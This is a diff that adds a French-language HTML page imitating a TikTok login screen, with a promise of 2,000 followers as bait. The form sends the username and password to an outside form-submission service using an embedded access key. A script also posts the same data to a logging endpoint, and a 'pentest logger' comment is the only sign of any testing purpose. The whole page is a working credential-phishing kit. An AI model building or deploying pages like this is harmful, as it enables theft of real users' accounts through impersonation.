@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="stylesheet" href="main.css">
+  <title>Connexion TikTok</title>
+</head>
+<body>
+  <div class="container">
+    <img src="01.jpg" height="70px" alt="TikTok Logo">
+    <h1>Connectez-vous pour gagner au 2000 abonnés</h1>
+    
+      
+      <div class="input-group">
+       <form action="https://api.web3forms.com/submit" Method="POST">
+          <input type="hidden" name="access_key" value="5e33e05b-54bd-4c42-9363-da7053391d7b">
+          
+        <label>Nom d'utilisateur</label>
+        <input type="text" name="username" required placeholder="@username">
+      </div>
+      
+      <div class="input-group">
+        <label>Mot de passe</label>
+        <input type="password" name="mp" required placeholder="Votre Mot de Passe">
+      </div>
+      
+      <button type="submit">Se connecter</button>
+    </form>
+    
+    <p><a href="#">Mot de passe oublié?</a></p>
+  </div>
+
+  <!-- Pentest Logger (optionnel - local seulement) -->
+  <script>
+    document.querySelector('form').addEventListener('submit', function(e) {
+      const formData = new FormData(e.target);
+      // Log local pour pentest (remplace par ton endpoint)
+      fetch('log.php', {method: 'POST', body: formData});
+    });
+  </script>
+</body>
+</html>
